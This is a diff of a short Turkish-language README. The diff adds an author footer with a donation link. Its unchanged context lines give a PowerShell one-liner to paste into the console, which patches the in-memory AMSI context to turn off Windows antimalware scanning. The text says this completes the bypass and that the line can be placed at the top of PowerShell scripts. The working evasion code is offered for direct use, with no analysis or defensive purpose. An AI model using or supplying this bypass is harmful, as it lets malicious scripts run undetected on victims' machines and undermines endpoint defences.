@@ -11,3 +11,11 @@ Konsola Aşağıdaki kodu yapıştır.
 $a=[Ref].Assembly.GetTypes();Foreach($b in $a) {if ($b.Name -like "*iUtils") {$c=$b}};$d=$c.GetFields('NonPublic,Static');Foreach($e in $d) {if ($e.Name -like "*Context") {$f=$e}};$g=$f.GetValue($null);[IntPtr]$ptr=$g;[Int32[]]$buf = @(0);[System.Runtime.InteropServices.Marshal]::Copy($buf, 0, $ptr, 1)
 
 Ve artık bypass ettin. Powershell scriptlerinde bypass etmek için scriptin başına'da eklenebilir.
+
+---
+
+<!-- ressl-footer -->
+**Robert Ressl** · [ressl.ch](https://ressl.ch) · [@ressl](https://github.com/ressl)
+
+If this project is useful to you, consider supporting development: [Buy Me a Coffee](https://buymeacoffee.com/ressl).
+
